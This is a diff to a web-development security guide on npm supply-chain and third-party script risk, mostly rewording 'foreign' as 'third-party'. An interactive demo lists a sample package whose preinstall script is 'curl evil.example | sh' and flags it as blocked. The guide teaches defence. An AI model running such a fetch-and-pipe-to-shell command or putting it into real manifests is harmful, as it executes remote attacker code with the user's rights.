@@ -17,22 +17,22 @@
     title: 'Supply-chain and third-party script risk: SRI, lockfiles, npm audit and sandboxing',
     concepts: ['security', 'devops', 'npm', 'iframe'],
     verified: '2026-12-29',
-    goal: 'After this guide you can name where foreign code gets into your project, and put something small and effective in the way at each of these places.',
-    ask: ['How many packages does the project have, with everything they bring along?', 'Who may publish?', 'Which foreign scripts are on the page?', 'Is there a page with a password or a card?'],
+    goal: 'After this guide you can name where third-party code gets into your project, and put something small and effective in the way at each of these places.',
+    ask: ['How many packages does the project have, with everything they bring along?', 'Who may publish?', 'Which untrusted scripts are on the page?', 'Is there a page with a password or a card?'],
     plain: 'You install a small package that formats dates. It brings along 30 others. One of their 40 authors has their password stolen on a Tuesday night. The thief publishes a new version, one that looks quite normal, with one line more: when **installing**, it copies all passwords from the computer. On Wednesday morning the pipeline runs `npm install`. Nobody has opened a browser, nobody has made a mistake, and yet the keys are gone.',
     start: {
       know: 'You know what npm and `package.json` are, and that you can load scripts from other servers.',
-      need: 'Follow the path of foreign code like a parcel: from the author to npm, to your computer, into your files, to the visitor. At **each** station you can put one small thing in the way. None is perfect. But five together stop nearly everything.'
+      need: 'Follow the path of third-party code like a parcel: from the author to npm, to your computer, into your files, to the visitor. At **each** station you can put one small thing in the way. None is perfect. But five together stop nearly everything.'
     },
     words: [
-      ['Supply chain', 'Everything foreign that your product rests on, and its path to you.'], ['Dependency', 'A package that yours needs, or that one of these needs.'], ['Install script', 'A command that a package runs when being installed.'], ['Lockfile', 'Writes down exactly which version with which content was installed.'], ['Fingerprint', 'A hash of the content. If one byte changes, it is a different one.'], ['npm ci', 'Installs exactly what is in the lockfile.'], ['Waiting period', 'Only take versions that are some days old.'], ['Typosquatting', 'A malicious package with nearly the right name.'], ['SRI', 'A fingerprint on a `<script>` tag.'], ['npm audit', 'Compares your packages with known gaps.'],
+      ['Supply chain', 'Everything from outside that your product rests on, and its path to you.'], ['Dependency', 'A package that yours needs, or that one of these needs.'], ['Install script', 'A command that a package runs when being installed.'], ['Lockfile', 'Writes down exactly which version, with which content, was installed.'], ['Fingerprint', 'A hash of the content. If one byte changes, it is a different one.'], ['npm ci', 'Installs exactly what is in the lockfile.'], ['Waiting period', 'Only take versions that are some days old.'], ['Typosquatting', 'A malicious package with nearly the right name.'], ['SRI', 'A fingerprint on a `<script>` tag.'], ['npm audit', 'Compares your packages with known gaps.'],
       ['SBOM', 'A list of ingredients: every package in your product, with its version.'],
       ['overrides', 'A rule in `package.json` that forces a version deep in the tree.'],
-      ['Licence', 'Says what you may do with foreign code.']
+      ['Licence', 'Says what you may do with third-party code.']
     ],
     big: [
       { figure: 'chain' },
-      { ordered: ['Fewer packages.', 'Nothing runs when installing.', 'The lockfile, and waiting.', 'Read each change to it, by program.', 'Foreign scripts on the page.', 'Sort the warnings.'] }
+      { ordered: ['Fewer packages.', 'Nothing runs when installing.', 'The lockfile, and waiting.', 'Read each change to it, by program.', 'Untrusted scripts on the page.', 'Sort the warnings.'] }
     ],
     lesson: [
       {
@@ -49,11 +49,11 @@
         title: 'Nothing runs when installing',
         body: [
           { word: ['Install script', 'A package may name a command that runs directly after downloading (`postinstall`). It has the same rights as you: it can read your files and the keys of the pipeline.'] },
-          'So foreign code first runs when **installing**, long before the browser. Hardly any package needs this. Switch it off:',
+          'So third-party code first runs when **installing**, long before the browser. Hardly any package needs this. Switch it off:',
           { code: { label: '.npmrc', lang: 'ini', src: "ignore-scripts=true\nmin-release-age=7" } },
           { play: { id: 'scripts', title: 'Try it: who wants to run something?', js: "const packages = [\n  { name: 'react', scripts: {} }, { name: 'pad', scripts: { test: 'node t.js' } },\n  { name: 'image-tool', scripts: { postinstall: 'node build.js' } }, { name: 'dates-2', scripts: { preinstall: 'curl evil.example | sh' } },\n];\nconst RUNS = ['preinstall', 'install', 'postinstall'], allowed = ['image-tool'];\nfor (const p of packages) {\n  const own = RUNS.filter(s => p.scripts[s]);\n  if (own.length) console.log(p.name.padEnd(11), allowed.includes(p.name) ? 'allowed, on the list' : 'BLOCKED: ' + p.scripts[own[0]]);\n}", task: 'Why does `test` not count among the dangerous ones?' } },
           'For the few that really need it (they compile something, for example), there is a short list of exceptions. Newer versions of npm have this switched off by themselves.',
-          'And in the pipeline two separate steps: **building** without keys, and **publishing** with keys but without foreign code.',
+          'And in the pipeline two separate steps: **building** without keys, and **publishing** with keys but without third-party code.',
           { think: { q: 'Install scripts are off. Is a malicious package now harmless?', a: 'No. It runs as soon as you import it: in the tests, when building, in the browser. But the most frequent and quickest way is closed.' } }
         ]
       },
@@ -83,7 +83,7 @@
         ]
       },
       {
-        title: 'Foreign scripts on the page',
+        title: 'Untrusted scripts on the page',
         body: [
           'Some code does not come through npm at all, but with a `<script src="https://other.example/x.js">`. The maker can exchange it at any time, and with it what runs on **your** page.',
           { word: ['SRI', 'With `integrity` you write the fingerprint on the tag. If the content is a different one, the browser refuses the script:'] },
@@ -96,7 +96,7 @@
             ['a partner with a surface of its own', 'an iframe on another domain']
           ] } },
           { demo: 0 },
-          { think: { q: 'A foreign script is on the page and turns malicious. What is the last wall?', a: 'The CSP with `connect-src`: it says where data may be **sent**. The script can then read, but has a hard time getting it out.' } }
+          { think: { q: 'An untrusted script is on the page and turns malicious. What is the last wall?', a: 'The CSP with `connect-src`: it says where data may be **sent**. The script can then read, but has a hard time getting it out.' } }
         ]
       },
       {
@@ -116,7 +116,7 @@
         body: [
           'The warning is about `tiny-parser 1.2.0`. You have never installed it. It came with `big-tool`, which came with `chart-lib`. And `chart-lib` has not published anything new for a year. What do you do?',
           'First ask **who** needs it: `npm ls tiny-parser` (or `npm explain`). It shows the way from your project to it.',
-          { word: ['overrides', 'An entry in `package.json`: "Wherever this package is needed, take **this** version." In Yarn it is called `resolutions`, in pnpm it stands under `overrides` as well.'] },
+          { word: ['overrides', 'An entry in `package.json`: "Wherever this package is needed, take **this** version." In Yarn it is called `resolutions`, in pnpm it is under `overrides` as well.'] },
           { code: { label: 'package.json', lang: 'json', src: "{\n  \"overrides\": {\n    \"tiny-parser\": \"1.2.1\",\n    \"big-tool\": { \"left-thing\": \"2.0.3\" }\n  }\n}", notes: ['The first line applies everywhere. The second one only below `big-tool`.'] } },
           { table: { title: 'Four steps, in this order', head: ['Step', 'When does it help?'], rows: [
             ['1. update normally: `npm update chart-lib`', 'the package in between already allows the repaired version. **Often this is enough.**'],
@@ -137,7 +137,7 @@
           'Then the question is answered in seconds: search 40 files for one name. Some customers and authorities demand such a file. In the EU, the Cyber Resilience Act will make it a duty for many products from December 2027 on.',
           { play: { id: 'sbom', title: 'Try it: who is affected?', task: 'Search for the licence `AGPL-3.0`. Which question would you ask the team?', js: "const sboms = {\n  shop:    [{ name: 'log-thing', version: '2.14.1', licence: 'MIT' }, { name: 'react', version: '19.2.0', licence: 'MIT' }],\n  admin:   [{ name: 'log-thing', version: '2.17.0', licence: 'MIT' }, { name: 'pdf-maker', version: '3.0.0', licence: 'AGPL-3.0' }],\n  website: [{ name: 'react', version: '19.2.0', licence: 'MIT' }],\n};\nconst older = (a, b) => { const x = a.split('.').map(Number), y = b.split('.').map(Number);\n  for (let i = 0; i < 3; i++) if (x[i] !== y[i]) return x[i] < y[i]; return false; };\nfor (const [app, list] of Object.entries(sboms)) {\n  const hit = list.find(p => p.name === 'log-thing' && older(p.version, '2.17.0'));\n  console.log(app.padEnd(8), hit ? 'AFFECTED: ' + hit.version : 'not affected');\n}" } },
           'And in this list there is a second thing that people like to forget:',
-          { word: ['Licence', 'Foreign code belongs to someone. The licence says what you may do with it. No licence means: you may do **nothing**.'] },
+          { word: ['Licence', 'Third-party code belongs to someone. The licence says what you may do with it. No licence means: you may do **nothing**.'] },
           { table: { title: 'The usual licences', head: ['Licence', 'In short', 'In a closed product?'], rows: [
             ['MIT, BSD, ISC', 'do what you like, but keep the notice', 'yes'],
             ['Apache 2.0', 'the same, with rules about patents', 'yes'],
@@ -181,12 +181,12 @@
       { wrong: 'Always the newest version on the first day.', right: 'Wait seven days, others discover the bad ones.' },
       { wrong: '"We have a lockfile, so we are safe."', right: 'It says "the same", not "good".' },
       { wrong: '`integrity` on a script that its maker keeps changing.', right: 'It breaks at the next update. Copy it or keep it away.' },
-      { wrong: 'Keys in the same step in which foreign packages run.', right: 'Build without keys, publish without foreign code.' },
+      { wrong: 'Keys in the same step in which third-party packages run.', right: 'Build without keys, publish without third-party code.' },
       { wrong: 'An `override` that nobody ever removes.', right: 'Write the date and the reason next to it. Later it holds back exactly the update that you need.' }
     ],
     say: [
       'I think along the path of the code: author, npm, our computers, our files, the browser. At each station I put something small in the way.',
-      'The most dangerous moment is installing, because foreign code can run there beside our keys. So install scripts are off, and the build step has no keys. We install with `npm ci` and only take versions that are at least a week old.',
+      'The most dangerous moment is installing, because third-party code can run there beside our keys. So install scripts are off, and the build step has no keys. We install with `npm ci` and only take versions that are at least a week old.',
       'A lockfile guarantees that it is the same, not that it is good. So a program reads each change: new packages, similar names, new scripts, other sources.',
       'For scripts from other servers I use SRI if the file never changes. The others stay away from pages with a password or a card. I sort audit warnings first by place, then by severity.'
     ],
@@ -200,7 +200,7 @@
       ['Which licences are a problem?', 'GPL and AGPL in a closed product, and packages without a licence. A check in the pipeline stops them early.']
     ],
     quiz: [
-      ['When does foreign code run for the first time?', 'When installing, by an install script.'],
+      ['When does third-party code run for the first time?', 'When installing, by an install script.'],
       ['What does the lockfile guarantee?', 'That it is the same content, not that it is good.'],
       ['Why wait seven days?', 'Most malicious versions are discovered by then.'],
       ['What does `integrity` do?', 'The browser refuses the script if its content is different.'],
@@ -249,7 +249,7 @@
         markup: `<div class="demo-stage"><b class="ur-q"></b></div><div class="demo-controls"><button type="button" data-a="2">Today</button><button type="button" data-a="1">In the next weekly update</button><button type="button" data-a="0">Postpone, with a reason and a date</button><button type="button" class="ur-n">Next</button></div><p class="demo-readout ur-r" aria-live="polite"></p>`,
         css: '',
         js(root, G) {
-          const $ = s => root.querySelector(s), N = ['Postpone it.', 'Next update.', 'Today.']; const Q = [['Critical, in the program that signs people in on the server', 2, 'It is reachable from outside.'], ['High, in a tool that only counts lines when building', 0, 'It only sees your own files.'], ['Low, in the browser: a slow search pattern', 1, 'It concerns only the visitor themselves.'], ['Critical, in a test tool', 0, 'Unless it runs in the pipeline beside the keys. Check this.'], ['High, in the browser: Markdown lets scripts through', 2, 'If foreign people write the texts, this is XSS.']]; let at = 0;
+          const $ = s => root.querySelector(s), N = ['Postpone it.', 'Next update.', 'Today.']; const Q = [['Critical, in the program that signs people in on the server', 2, 'It is reachable from outside.'], ['High, in a tool that only counts lines when building', 0, 'It only sees your own files.'], ['Low, in the browser: a slow search pattern', 1, 'It concerns only the visitor themselves.'], ['Critical, in a test tool', 0, 'Unless it runs in the pipeline beside the keys. Check this.'], ['High, in the browser: Markdown lets scripts through', 2, 'If strangers write the texts, this is XSS.']]; let at = 0;
           const draw = () => { G.put($('.ur-q'), Q[at][0]); G.put($('.ur-r'), 'Warning ' + (at + 1) + ' of ' + Q.length); };
           for (const b of root.querySelectorAll('[data-a]')) b.addEventListener('click', () => { const [, a, w] = Q[at]; G.put($('.ur-r'), (+b.dataset.a === a ? 'Right. ' : N[a] + ' ') + w); });
           $('.ur-n').addEventListener('click', () => { at = (at + 1) % Q.length; draw(); }); draw();
@@ -257,11 +257,11 @@
         read: 'Ask twice: does it reach someone from outside? And can that person influence it?'
       }
     ],
-    prereqs: [['security-headers-csp', 'from where the page may load'], ['xss', 'what foreign code can do on the page']],
+    prereqs: [['security-headers-csp', 'from where the page may load'], ['xss', 'what third-party code can do on the page']],
     related: ['security-headers-csp', 'xss', 'trusted-types-dom-sinks', 'mfe-partner-remote-checkout-sandbox', 'tame-third-party-scripts'],
     staff: [
       '"Do we have it?" has to take five minutes.',
-      'Building without keys, publishing without foreign code.',
+      'Building without keys, publishing without third-party code.',
       'Update weekly, small and boring.',
       'Offer marketing a way, do not just forbid.'
     ],
@@ -275,7 +275,7 @@
       ['esbuild: Metafile', 'https://esbuild.github.io/api/#metafile']
     ],
     portal: {
-      good: ['Foreign code runs for the first time **when installing**, beside your keys: `ignore-scripts=true`, `min-release-age=7`, and `npm ci` in the pipeline. The lockfile says "the same", not "good". So a small program reads each change: new package, similar name, same version with other content, new script, another source.', 'SRI (`integrity` and `crossorigin`) only for files that **never change**, otherwise copy them. No foreign scripts on pages with a password or card, and `connect-src` as the last wall. Sort `npm audit` first by **place** (browser, server, build), then by severity. Build without keys, publish without foreign code.'],
+      good: ['Third-party code runs for the first time **when installing**, beside your keys: `ignore-scripts=true`, `min-release-age=7`, and `npm ci` in the pipeline. The lockfile says "the same", not "good". So a small program reads each change: new package, similar name, same version with other content, new script, another source.', 'SRI (`integrity` and `crossorigin`) only for files that **never change**, otherwise copy them. No untrusted scripts on pages with a password or card, and `connect-src` as the last wall. Sort `npm audit` first by **place** (browser, server, build), then by severity. Build without keys, publish without third-party code.'],
       code: { lang: 'js', tags: ['npm', 'lockfile', 'supply chain', 'sri'], src: "// in each pull request: what does the change to package-lock.json bring in?\nexport function review(before, after, registry = 'https://registry.npmjs.org/') {\n  const found = [];\n  for (const [path, p] of Object.entries(after.packages)) {\n    const old = before.packages[path];\n    if (!path || p.link) continue;\n    if (old && old.integrity === p.integrity && old.resolved === p.resolved) continue;\n    const say = why => found.push(`${path}@${p.version}: ${why}`);\n    if (!old) say('new');\n    if (old?.version === p.version) say('same version, other content');\n    if (!p.integrity) say('no fingerprint');\n    if (!p.resolved?.startsWith(registry)) say(`comes from ${p.resolved}`);\n    if (p.hasInstallScript && !old?.hasInstallScript) say('wants to run a script');\n  }\n  return found;                                            // empty: say nothing\n}" }
     }
   });
